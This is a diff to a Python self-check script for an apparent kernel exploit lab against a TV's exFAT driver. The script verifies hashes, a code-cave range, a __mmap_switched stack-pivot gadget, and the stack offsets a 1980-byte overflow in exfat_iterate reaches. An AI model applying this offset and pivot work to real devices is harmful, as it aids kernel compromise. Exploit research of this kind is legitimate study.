@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """Pre-flight self-check.  Exit 0 only if every check passes.  Stdlib only.
 
-    selfcheck.py [uImage] [exfat_core.ko]
+    selfcheck.py [uImage] [exfat_core.ko] [exfat_fs.ko]
 
 Defaults to backups/artifacts/.  The checks, in order:
 
@@ -11,6 +11,8 @@ Defaults to backups/artifacts/.  The checks, in order:
                    address at the VA as written (mapping_test.verify)
   cave             bounds and zero fill
   driver frame     the frame layout and the live `ip`, read from the module bytes
+  1420             derived from exfat_fs.ko, and how far a 1980-byte overflow
+                   reaches relative to the top of the kernel stack (printed)
   fallback pivot   the __mmap_switched gadget and one link (pivot_scan)
 
 History so nobody re-learns it: the first version of this file read the kernel
@@ -30,13 +32,14 @@ HERE = os.path.dirname(os.path.abspath(__file__))
 sys.path.insert(0, HERE)
 ARTIFACTS = os.path.join(HERE, "..", "backups", "artifacts")
 from kernelimage import (  # noqa: E402
-    OP_ADD, OP_SUB, KernelImage, branch_target, dp_imm, dp_reg, ldm, mov, push,
+    OP_ADD, OP_SUB, KernelImage, branch_target, dp_imm, dp_reg, exported_symbols, ldm, mov, push,
 )
 from komodule import KernelModule  # noqa: E402
 
 SHA256 = {
     "uImage-2743.bin": "72b2673e1e7b200cd3640a929e52609548e6e2e36e6d09923589d9cc6cf56453",
     "exfat_core.ko": "9905f0dd05deac7431b4e004288e9960ad6150a1f0959ea0506cc20ccc763d48",
+    "exfat_fs.ko": "ecba9abb41246e94310c1f4cefb887e54a3c7f554220e747b71715a0fb6cff42",
 }
 CAVE = (0xC0008358, 0xC0009000)          # 3240 zero bytes, USB-EXPLOIT.md §4
 PIVOT = 0xC00096C8                       # __mmap_switched: mov sp, ip ; ...
@@ -66,17 +69,19 @@ def artifact(name, override):
 def main(argv):
     kernel_path = artifact("uImage-2743.bin", argv[1] if len(argv) > 1 else None)
     module_path = artifact("exfat_core.ko", argv[2] if len(argv) > 2 else None)
+    fs_path = artifact("exfat_fs.ko", argv[3] if len(argv) > 3 else None)
 
     print("=== lab-exfat self-check ===")
     print("-- artifacts")
-    for path, expected in ((kernel_path, SHA256["uImage-2743.bin"]),
-                           (module_path, SHA256["exfat_core.ko"])):
+    for path, name in ((kernel_path, "uImage-2743.bin"), (module_path, "exfat_core.ko"),
+                       (fs_path, "exfat_fs.ko")):
+        expected = SHA256[name]
         if not os.path.exists(path):
-            chk("sha256 " + os.path.basename(path), False, "MISSING")
+            chk("sha256 " + name, False, "MISSING")
             continue
         with open(path, "rb") as handle:
             digest = hashlib.sha256(handle.read()).hexdigest()
-        chk("sha256 " + os.path.basename(path), digest == expected, digest[:16] + "...")
+        chk("sha256 " + name, digest == expected, digest[:16] + "...")
 
     print("-- trigger model")
     sim = load("simloop")
@@ -160,6 +165,42 @@ def main(argv):
     chk("simloop slots match the frame (uniname = fp-560, r4 at fp-40, pc at fp-4)",
         sim.SLOTS[520] == "saved r4" and sim.SLOTS[556] == "saved pc"
         and 560 - 40 == 520 and 560 - 4 == 556)
+
+    print("-- the 1420 figure and the room above it (exfat_fs.ko + kernel)")
+    if os.path.exists(fs_path):
+        fs = KernelModule(fs_path)
+        iterate = "exfat_iterate"
+        chk("exfat_iterate: push {r4-r11,fp,ip,lr,pc} ; sub fp, ip, #4 ; sub sp, sp, #0x36c",
+            fs.words(iterate, 0, 4) == [mov(12, 13), push([4, 5, 6, 7, 8, 9, 10, 11, 12, 14, 15]),
+                                        dp_imm(OP_SUB, 11, 12, 4), dp_imm(OP_SUB, 13, 13, 0x36C)])
+        base, _size, shndx = fs.symbol(iterate)
+        reloc = fs.relocs.get((shndx, base + 0xB0))
+        chk("exfat_iterate passes de = fp-0x36c to FsReadDir at +0xb0",
+            fs.word(iterate, 0xA0) == dp_imm(OP_SUB, 1, 11, 0x36C)
+            and fs.word(iterate, 0xB0) & 0x0F000000 == 0x0B000000
+            and reloc is not None and reloc[1] == 28
+            and fs._symbol_name(reloc[0]) == "FsReadDir")
+        # sp at the call = fp - 40 (the 11-register push) - 0x36c, so de - sp = 40.
+        # ffsReadDir's entry sp is that sp - 32 (FsReadDir's 8-register push), its fp is
+        # entry sp - 4, uniname is fp - 560, and ip = de + 0x310 on the success path.
+        call_sp = 0
+        de = call_sp + 40
+        fp_ffs = call_sp - 32 - 4
+        uniname = fp_ffs - 560
+        ip = de + 0x310
+        chk("ip = uniname + 1420 on this TV's modules", ip - uniname == 1420,
+            f"de = sp+{de - call_sp}, uniname = sp{uniname:+d}, ip = sp{ip:+d}")
+        from stack_margin import OVERFLOW_PAST_ITERATE_ENTRY, S_FRAME_SIZE, call_sites, frame_of
+        iterate_dir = exported_symbols(kernel)["iterate_dir"]
+        _s, f1 = frame_of(kernel, iterate_dir)
+        for site in call_sites(kernel, iterate_dir):
+            start, f0 = frame_of(kernel, site)
+            room = S_FRAME_SIZE + f0 + f1
+            margin = room - OVERFLOW_PAST_ITERATE_ENTRY
+            print(f"       caller 0x{start:08x} (frame {f0}) + iterate_dir ({f1}) + pt_regs "
+                  f"({S_FRAME_SIZE}) = {room} bytes above exfat_iterate; a 1980-byte overflow "
+                  f"ends {OVERFLOW_PAST_ITERATE_ENTRY} above it: "
+                  + (f"margin {margin:+d}" if margin >= 0 else f"OVERRUNS the stack top by {-margin} bytes"))
 
     print("-- fallback pivot")
     chk("__mmap_switched gadget at 0x%08x" % PIVOT, kernel.words(PIVOT, 4) == [
